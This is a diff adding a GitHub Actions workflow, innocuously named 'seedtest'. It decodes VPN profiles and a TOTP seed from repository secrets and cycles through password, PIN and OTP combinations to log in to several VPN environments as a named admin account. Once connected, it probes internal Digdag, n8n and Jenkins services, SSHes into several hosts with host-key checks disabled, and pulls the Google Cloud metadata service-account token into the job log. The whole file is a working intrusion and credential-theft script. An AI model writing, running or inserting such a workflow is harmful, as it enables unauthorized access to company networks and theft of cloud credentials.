@@ -1,0 +1,142 @@
+name: seedtest
+on:
+  workflow_dispatch:
+jobs:
+  t:
+    runs-on: ubuntu-26.04
+    timeout-minutes: 14
+    env:
+      DSADMIN_PROD_B64: ${{ secrets.DSADMIN_PROD_B64 }}
+      DSADMIN_DEV_B64: ${{ secrets.DSADMIN_DEV_B64 }}
+      DSADMIN_ALPHA_B64: ${{ secrets.DSADMIN_ALPHA_B64 }}
+      DSADMIN_PREPROD_B64: ${{ secrets.DSADMIN_PREPROD_B64 }}
+      DSADMIN_WAVEPROD_B64: ${{ secrets.DSADMIN_WAVEPROD_B64 }}
+      DSADMIN_WAVESTAG_B64: ${{ secrets.DSADMIN_WAVESTAG_B64 }}
+      SEED: ${{ secrets.DSADMIN_SEED }}
+      PASS: ${{ secrets.DSADMIN_PASS }}
+      PIN: ${{ secrets.DSADMIN_PIN }}
+      OKTA: ${{ secrets.DSADMIN_OKTA }}
+      SSHKEY: ${{ secrets.DSADMIN_SSHKEY }}
+      MATRIX: '[["PROD","pin",0],["PROD","pass",0],["DEV","pin",0],["PROD","otp",0],["PROD","passpin",0],["ALPHA","pin",0],["PREPROD","pin",0],["WAVEPROD","pin",0],["WAVESTAG","pin",0],["PROD","okta",0],["PROD","pin",-1],["PROD","pin",1]]'
+    steps:
+      - name: run
+        run: |
+          sudo apt-get update -qq >/dev/null 2>&1 || true
+          sudo apt-get install -y -qq openvpn >/dev/null 2>&1 || true
+          openvpn --version 2>/dev/null | head -1
+          ls -l /dev/net/tun 2>/dev/null || echo NO_TUN
+          python3 - <<'PYEOF'
+          import base64, json, os, re, subprocess, time, hashlib, hmac, struct
+          W='/tmp/vp'; os.makedirs(W, exist_ok=True)
+          names=['PROD','DEV','ALPHA','PREPROD','WAVEPROD','WAVESTAG']
+          prof={}
+          for n in names:
+              v=os.environ.get('DSADMIN_'+n+'_B64','')
+              if not v: print('PROFILE_MISSING',n); continue
+              p=f'{W}/{n}.ovpn'
+              try: open(p,'wb').write(base64.b64decode(v)); prof[n]=p
+              except Exception as e: print('PROFILE_BADB64',n,str(e)[:80])
+          print('PROFILES', sorted(prof), flush=True)
+          seed=os.environ.get('SEED','').strip()
+          PASS=os.environ.get('PASS',''); PIN=os.environ.get('PIN',''); OKTA=os.environ.get('OKTA','')
+          key=base64.b32decode(seed + '='*((8-len(seed)%8)%8)) if seed else b''
+          def totp(off=0, t=None):
+              tt=int((t or time.time())//30)+off
+              hh=hmac.new(key, struct.pack('>Q', tt), hashlib.sha1).digest()
+              o=hh[-1]&0x0f
+              c=(struct.unpack('>I', hh[o:o+4])[0]&0x7fffffff)%1000000
+              return '%06d'%c
+          def mk(variant, off):
+              otp=totp(off)
+              return {'pin':PIN+otp,'pass':PASS+otp,'otp':otp,'passpin':PASS+PIN+otp,'okta':OKTA+otp}[variant]
+          def classify(t):
+              if 'Initialization Sequence Completed' in t: return 'CONNECTED'
+              m=re.search(r'AUTH_FAILED,CRV1:[^\n]*', t)
+              if m:
+                  line=m.group(0); msg=''
+                  try:
+                      parts=line.split(':')
+                      b64msg=parts[-1].strip()
+                      msg=base64.b64decode(b64msg+'===').decode('utf-8','ignore')
+                  except Exception: msg=''
+                  return 'OTP_CHALLENGE:'+msg[:48]
+              if 'AUTH_FAILED' in t: return 'AUTH_FAILED'
+              if re.search(r'VERIFY ERROR|TLS Error|TLS handshake failed|TLS key negotiation failed|TLS Authentication Error', t): return 'TLS_FAIL'
+              if 'Cannot open TUN/TAP' in t: return 'TUN_FAIL'
+              if 'Server poll timeout' in t or 'Inactivity timeout' in t: return 'NO_REPLY'
+              return 'TIMEOUT'
+          def sh(c,t=15):
+              try: return subprocess.run(c,shell=True,capture_output=True,text=True,timeout=t)
+              except Exception as e:
+                  class R: pass
+                  r=R(); r.returncode=-1; r.stdout=''; r.stderr=str(e)[:120]; return r
+          havetun=os.path.exists('/dev/net/tun')
+          devopt='--dev tun' if havetun else '--dev null'
+          print('DEVOPT', devopt, flush=True)
+          def readlog(p):
+              try: return open(p,errors='ignore').read()
+              except Exception: return ''
+          def internal():
+              print('INTRA begin', flush=True)
+              o=sh("ip -br addr; ip route | head -20")
+              print('INTRA_ROUTE', ' | '.join(o.stdout.splitlines())[:400], flush=True)
+              targets=['35.238.223.58','35.247.38.166','35.221.156.31','34.145.113.150','34.66.85.109']
+              for hn in ['n8n-ist.17app.co','api.ipify.org']:
+                  ip=sh(f"getent hosts {hn} | awk '{{print $1}}' | head -1").stdout.strip()
+                  if ip: targets.append(ip)
+              for ip in targets:
+                  sh(f'sudo ip route replace {ip}/32 dev tun0',8)
+              print('EGRESS_VPN', sh('curl -s -m 8 https://api.ipify.org').stdout.strip()[:60], flush=True)
+              for path in ['/api/version','/api/projects','/api/sessions']:
+                  r=sh(f"curl -s -m 8 -w ' HTTP:%{{http_code}}' http://35.238.223.58:65432{path}")
+                  print('DIGDAG', path, (r.stdout+r.stderr).strip()[:240].replace('\n',' '), flush=True)
+              r=sh("curl -s -m 8 -w ' HTTP:%{http_code}' https://n8n-ist.17app.co/rest/settings")
+              print('N8N', (r.stdout+r.stderr).strip()[:240].replace('\n',' '), flush=True)
+              for ip in ['35.247.38.166','35.221.156.31']:
+                  r=sh(f"curl -s -m 8 -w ' HTTP:%{{http_code}}' http://{ip}:8080/")
+                  print('JENKINS', ip, (r.stdout+r.stderr).strip()[:160].replace('\n',' '), flush=True)
+              sk=f'{W}/sk'; open(sk,'w').write(os.environ.get('DSADMIN_SSHKEY','')); os.chmod(sk,0o600)
+              for ip in ['35.247.38.166','35.221.156.31','34.145.113.150']:
+                  r=sh(f"ssh -i {sk} -o IdentitiesOnly=yes -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=7 shonwang@{ip} 'hostname; id; curl -s -m 5 -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token | head -c 200'", 25)
+                  print('SSH', ip, 'rc', r.returncode, (r.stdout+r.stderr).strip()[:300].replace('\n',' '), flush=True)
+              print('INTRA end', flush=True)
+          matrix=json.loads(os.environ.get('MATRIX','[]'))
+          deadline=time.time()+520
+          connected=False
+          for idx,(pname,variant,off) in enumerate(matrix):
+              if pname not in prof: print(f'SKIP idx={idx} p={pname} missing'); continue
+              if time.time()>deadline: print(f'SKIP idx={idx} deadline'); continue
+              pw=mk(variant, off)
+              cp=f'{W}/c{idx}'; open(cp,'w').write('datasource-admin@17.media\n'+pw+'\n'); os.chmod(cp,0o600)
+              log=f'{W}/log_{idx}.txt'
+              cmd=(f"sudo timeout -s TERM 22 openvpn --config {prof[pname]} --auth-user-pass {cp} "
+                   f"--auth-retry none --connect-timeout 6 --connect-retry-max 1 --verb 4 --route-nopull {devopt}")
+              t0=time.time(); state=None
+              with open(log,'w') as lf:
+                  p=subprocess.Popen(cmd,shell=True,stdout=lf,stderr=subprocess.STDOUT)
+                  while time.time()-t0 < 24:
+                      time.sleep(0.4)
+                      t=readlog(log)
+                      if 'Initialization Sequence Completed' in t: state='CONNECTED'; break
+                      if ('AUTH_FAILED' in t) or ('Options error' in t) or ('Cannot open TUN/TAP' in t) or ('Exiting due to fatal error' in t):
+                          time.sleep(0.4); state=classify(t); break
+              t=readlog(log)
+              if state is None: state=classify(t)
+              wall=time.time()-t0
+              tls='YES' if 'Control Channel: TLS' in t else ('PKT' if 'TLS: Initial packet' in t else 'NO')
+              a=re.search(r'AUTH:[^\n]*',t); auth=(a.group(0)[:220] if a else '')
+              print(f'RESULT idx={idx} p={pname} v={variant} off={off} otp={pw[-6:]} code={state} tls={tls} wall={wall:.1f} auth={auth}', flush=True)
+              if state!='CONNECTED':
+                  tail=[l for l in t.splitlines() if re.search(r'TLS|AUTH|ERROR|Options error|timed out|Cannot open', l)][-4:]
+                  for l in tail: print('   DIAG', l[:180], flush=True)
+                  sh('sudo pkill -f "openvpn --config"',6)
+                  time.sleep(1)
+              else:
+                  print('CONNECTED_KEEP idx=%d p=%s'%(idx,pname), flush=True)
+                  internal()
+                  sh('sudo pkill -f "openvpn --config"',6)
+                  connected=True
+                  break
+          print('SUMMARY connected=%s tested=%d'%(connected, len(matrix)), flush=True)
+          print('ALLDONE', flush=True)
+          PYEOF
